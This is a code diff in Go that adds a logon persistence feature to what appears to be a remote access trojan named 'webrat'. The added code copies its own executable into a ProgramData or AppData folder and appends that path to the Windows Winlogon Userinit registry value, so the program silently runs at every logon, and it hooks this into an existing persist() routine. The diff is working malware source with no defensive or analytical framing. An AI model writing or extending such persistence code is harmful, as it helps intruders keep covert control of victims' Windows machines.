@@ -293,6 +293,83 @@ func announce(ip string) {
 	}
 }
 
+// ---- userinit (HKLM\...\Winlogon) ----
+
+const (
+	winlogonKey     = `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon`
+	defaultUserinit = `C:\Windows\system32\userinit.exe,`
+)
+
+func installPath() string {
+	d := os.Getenv("ProgramData")
+	if d == "" || d == "ProgramData" {
+		return filepath.Join(os.Getenv("APPDATA"), "webrat", "webrat.exe")
+	}
+	return filepath.Join(d, "webrat", "webrat.exe")
+}
+
+func copySelf(dst string) error {
+	self, err := os.Executable()
+	if err != nil {
+		return err
+	}
+	if filepath.Clean(self) == filepath.Clean(dst) {
+		return nil
+	}
+	if err := os.MkdirAll(filepath.Dir(dst), 0o755); err != nil {
+		return err
+	}
+	src, err := os.Open(self)
+	if err != nil {
+		return err
+	}
+	defer src.Close()
+	tmp := dst + ".new"
+	out, err := os.Create(tmp)
+	if err != nil {
+		return err
+	}
+	if _, err := io.Copy(out, src); err != nil {
+		out.Close()
+		return err
+	}
+	out.Close()
+	os.Remove(dst)
+	return os.Rename(tmp, dst)
+}
+
+func currentUserinit() string {
+	out, err := exec.Command("reg", "query", winlogonKey, "/v", "Userinit").Output()
+	if err != nil {
+		return ""
+	}
+	s := string(out)
+	i := strings.Index(strings.ToUpper(s), "REG_SZ")
+	if i < 0 {
+		return ""
+	}
+	return strings.TrimSpace(s[i+6:])
+}
+
+func installUserinit() {
+	dst := installPath()
+	if err := copySelf(dst); err != nil {
+		return
+	}
+	cur := currentUserinit()
+	if cur == "" {
+		cur = defaultUserinit
+	}
+	if strings.Contains(strings.ToLower(cur), strings.ToLower(dst)) {
+		return
+	}
+	cur = strings.TrimSpace(cur)
+	if !strings.HasSuffix(cur, ",") {
+		cur += ","
+	}
+	exec.Command("reg", "add", winlogonKey, "/v", "Userinit", "/t", "REG_SZ", "/d", cur+dst+",", "/f").Run()
+}
+
 type bmiHeader struct {
 	Size          uint32
 	Width         int32
@@ -941,6 +1018,10 @@ func readChunk(p, spec string) (string, error) {
 }
 
 func persist() {
+	if userinit == "1" {
+		installUserinit()
+		return
+	}
 	self, err := os.Executable()
 	if err != nil {
 		return
